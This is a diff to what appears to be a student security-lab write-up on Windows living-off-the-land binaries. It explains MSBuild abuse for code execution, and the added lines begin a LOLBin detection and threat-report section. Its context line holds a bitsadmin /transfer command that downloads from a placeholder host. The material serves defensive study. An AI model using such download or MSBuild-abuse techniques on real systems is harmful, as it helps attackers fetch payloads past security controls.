@@ -391,3 +391,8 @@ bitsadmin /transfer myDownloadJob /download /priority normal http://example.com 
 ## Why is msbuild dangerous with .NET installed?
 MSBuild is trusted Microsoft build infrastructure and can process project files containing executable build tasks. Therefore, an attacker who can supply a crafted project can potentially obtain code execution through a legitimate signed binary. Development environments are particularly exposed because MSBuild has a legitimate purpose there, making blanket blocking difficult.
 
+
+<h1> Task 4: LOLBin Detection and Threat Report </h1>
+<h2> Part A: Detection </h2>
+<h2> whoami.exe </h2>
+<img width="1083" height="911" alt="image" src="https://github.com/user-attachments/assets/cfdd999f-50b1-4a42-a6c6-c2916453cb54" />
